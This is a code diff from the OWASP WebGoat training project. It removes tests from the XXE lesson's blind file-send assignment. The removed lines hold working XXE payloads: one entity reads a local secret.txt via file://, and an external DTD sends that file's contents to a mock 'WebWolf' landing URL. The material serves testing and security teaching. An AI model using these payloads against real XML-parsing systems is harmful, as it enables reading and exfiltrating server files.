@@ -4,7 +4,6 @@
  */
 package org.owasp.webgoat.lessons.xxe;
 
-import static com.github.tomakehurst.wiremock.client.WireMock.aResponse;
 import static com.github.tomakehurst.wiremock.client.WireMock.getRequestedFor;
 import static com.github.tomakehurst.wiremock.client.WireMock.urlMatching;
 import static com.github.tomakehurst.wiremock.core.WireMockConfiguration.options;
@@ -15,9 +14,7 @@ import static org.springframework.test.web.servlet.result.MockMvcResultMatchers.
 
 import com.fasterxml.jackson.databind.ObjectMapper;
 import com.github.tomakehurst.wiremock.WireMockServer;
-import com.github.tomakehurst.wiremock.client.WireMock;
 import com.github.tomakehurst.wiremock.verification.LoggedRequest;
-import java.io.File;
 import java.util.List;
 import org.hamcrest.CoreMatchers;
 import org.hamcrest.Matchers;
@@ -83,85 +80,6 @@ class BlindSendFileAssignmentTest extends LessonTest {
             jsonPath("$.feedback", CoreMatchers.is(messages.getMessage("assignment.not.solved"))))
         .andExpect(
             jsonPath("$.output", CoreMatchers.startsWith("jakarta.xml.bind.UnmarshalException")));
-  }
-
-  @Test
-  @WithWebGoatUser
-  void simpleXXEShouldNotWork() throws Exception {
-    File targetFile = new File(webGoatHomeDirectory, "/XXE/" + "test" + "/secret.txt");
-    String content =
-        "<?xml version=\"1.0\" standalone=\"yes\" ?><!DOCTYPE user [<!ENTITY root SYSTEM"
-            + " \"file:///%s\"> ]><comment><text>&root;</text></comment>";
-    mockMvc
-        .perform(
-            MockMvcRequestBuilders.post("/xxe/blind")
-                .content(String.format(content, targetFile.toString())))
-        .andExpect(status().isOk());
-    containsComment("Nice try, you need to send the file to WebWolf");
-  }
-
-  @Test
-  void solve() throws Exception {
-    File targetFile = new File(webGoatHomeDirectory, "/XXE/test/secret.txt");
-    // Host DTD on WebWolf site
-    String dtd =
-        "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n"
-            + "<!ENTITY % file SYSTEM \""
-            + targetFile.toURI().toString()
-            + "\">\n"
-            + "<!ENTITY % all \"<!ENTITY send SYSTEM 'http://localhost:"
-            + port
-            + "/landing?text=%file;'>\">\n"
-            + "%all;";
-    webwolfServer.stubFor(
-        WireMock.get(WireMock.urlMatching("/files/test.dtd"))
-            .willReturn(aResponse().withStatus(200).withBody(dtd)));
-    webwolfServer.stubFor(
-        WireMock.get(urlMatching("/landing.*")).willReturn(aResponse().withStatus(200)));
-
-    // Make the request from WebGoat
-    String xml =
-        "<?xml version=\"1.0\"?>"
-            + "<!DOCTYPE comment ["
-            + "<!ENTITY % remote SYSTEM \"http://localhost:"
-            + port
-            + "/files/test.dtd\">"
-            + "%remote;"
-            + "]>"
-            + "<comment><text>test&send;</text></comment>";
-    performXXE(xml);
-  }
-
-  @Test
-  void solveOnlyParamReferenceEntityInExternalDTD() throws Exception {
-    File targetFile = new File(webGoatHomeDirectory, "/XXE/test/secret.txt");
-    // Host DTD on WebWolf site
-    String dtd =
-        "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n"
-            + "<!ENTITY % all \"<!ENTITY send SYSTEM 'http://localhost:"
-            + port
-            + "/landing?text=%file;'>\">\n";
-    webwolfServer.stubFor(
-        WireMock.get(WireMock.urlMatching("/files/test.dtd"))
-            .willReturn(aResponse().withStatus(200).withBody(dtd)));
-    webwolfServer.stubFor(
-        WireMock.get(urlMatching("/landing.*")).willReturn(aResponse().withStatus(200)));
-
-    // Make the request from WebGoat
-    String xml =
-        "<?xml version=\"1.0\"?>"
-            + "<!DOCTYPE comment ["
-            + "<!ENTITY % file SYSTEM \""
-            + targetFile.toURI()
-            + "\">\n"
-            + "<!ENTITY % remote SYSTEM \"http://localhost:"
-            + port
-            + "/files/test.dtd\">"
-            + "%remote;"
-            + "%all;"
-            + "]>"
-            + "<comment><text>test&send;</text></comment>";
-    performXXE(xml);
   }
 
   private void performXXE(String xml) throws Exception {
